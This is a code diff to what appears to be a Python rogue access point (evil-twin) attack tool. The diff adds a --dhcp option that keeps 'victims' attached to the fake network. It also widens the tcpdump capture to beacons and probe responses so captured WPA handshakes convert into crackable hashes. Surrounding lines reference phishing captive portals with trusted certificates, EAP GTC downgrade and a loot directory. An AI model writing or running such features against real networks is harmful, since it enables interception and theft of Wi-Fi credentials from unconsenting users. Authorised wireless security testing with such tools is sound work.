@@ -519,6 +519,8 @@ def cmd_run(args):
         die("--negotiate gtc_downgrade requires --auth wpa-eap")
     if args.portal and args.auth != "open":
         die("--portal requires --auth open")
+    if args.dhcp and args.portal:
+        die("--dhcp is implied by --portal")
     if args.portal_domain:
         if not args.portal:
             die("--portal-domain requires --portal")
@@ -596,13 +598,16 @@ def cmd_run(args):
         len(args.known_ssids or [])))
     print("[*] waiting for victims... Ctrl-C to stop\n")
 
-    # captive portal stack
-    if args.portal:
+    # DHCP+DNS stack (implied by --portal; --dhcp keeps PSK/EAP victims
+    # associated instead of dropping into an endless rejoin loop)
+    want_dhcp = args.portal or args.dhcp
+    if want_dhcp:
         run(["ip", "addr", "add", "%s/%d" % (PORTAL_NET, 24), "dev", args.iface],
             check=False)
         dnsmasq_log = os.path.join(LOG_DIR, "dnsmasq-%s.log" % ts)
         children.append(("dnsmasq", start_dnsmasq(
             args.iface, os.path.join(RUN_DIR, "dnsmasq-%s.conf" % ts), dnsmasq_log)))
+    if args.portal:
         if args.portal_domain:
             # HTTP: 302 probes to our real domain; HTTPS: serve the portal
             # with a publicly-trusted cert - clients see zero warnings
@@ -662,9 +667,13 @@ def cmd_run(args):
         run(["iw", "dev", mon, "set", "channel", str(args.channel or 6)],
             capture_output=True)
         pcap_path = os.path.join(LOOT_DIR, "handshake-%s.cap" % ts)
+        # EAPOL plus our AP's beacons/probe responses: hcxpcapngtool needs a
+        # beacon to map BSSID->ESSID, an EAPOL-only capture yields no hash.
+        # -U = packet-buffered, so the file is usable even after a hard kill.
         children.append(("tcpdump", subprocess.Popen(
-            ["/usr/sbin/tcpdump", "-i", mon, "-w", pcap_path,
-             "ether", "proto", "0x888e"],
+            ["/usr/sbin/tcpdump", "-U", "-i", mon, "-w", pcap_path,
+             "ether proto 0x888e or (type mgt subtype beacon) "
+             "or (type mgt subtype probe-resp)"],
             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)))
         print("[*] capturing EAPOL handshakes on %s -> %s" % (mon, pcap_path))
 
@@ -1995,6 +2004,10 @@ def main():
                         "(default: %s)" % PORTAL_KEY_PATH)
     r.add_argument("--capture", action="store_true",
                    help="capture EAPOL handshakes (wpa-psk), convert to 22000 on stop")
+    r.add_argument("--dhcp", action="store_true",
+                   help="run DHCP+DNS for victims without the portal (wpa-psk/"
+                        "wpa-eap): keeps phones attached instead of the "
+                        "connect/drop retry loop")
     r.add_argument("--cloaking", default="none", choices=["none", "full", "zeroes"],
                    help="hide SSID in beacons (full=hidden, zeroes=zero-length)")
     r.add_argument("--responder", action="store_true",
